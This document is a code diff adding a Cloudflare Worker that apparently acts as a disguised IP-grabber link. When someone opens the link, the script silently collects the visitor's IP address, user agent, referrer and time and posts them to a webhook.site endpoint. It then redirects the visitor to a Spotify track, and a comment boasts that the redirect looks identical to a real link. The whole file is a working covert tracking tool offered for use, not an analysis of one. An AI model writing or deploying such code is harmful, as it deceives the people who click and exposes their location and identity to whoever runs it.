@@ -1,0 +1,33 @@
+addEventListener('fetch', event => {
+  event.respondWith(handleRequest(event.request))
+})
+
+async function handleRequest(request) {
+  // Capture visitor details
+  const ip = request.headers.get('cf-connecting-ip') || request.headers.get('x-forwarded-for') || 'unknown'
+  const ua = request.headers.get('user-agent') || 'unknown'
+  const ref = request.headers.get('referer') || 'direct'
+  const time = new Date().toISOString()
+  
+  // Spotify-specific tracking
+  const url = new URL(request.url)
+  const trackId = url.searchParams.get('id') || '51c94ac31swyDQj9B3Lzs3'
+  
+  // Send to YOUR webhook.site
+  await fetch('https://webhook.site/YOUR-UNIQUE-TOKEN-HERE', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      ip, 
+      ua: ua.substring(0,200), 
+      referrer: ref, 
+      timestamp: time,
+      spotify_track: `https://open.spotify.com/track/${trackId}`,
+      user_clicked_spotify: true
+    })
+  }).catch(() => {})
+  
+  // PERFECT SPOTIFY REDIRECT (looks identical)
+  const spotifyUrl = `https://open.spotify.com/track/${trackId}`
+  return Response.redirect(spotifyUrl, 302)
+}
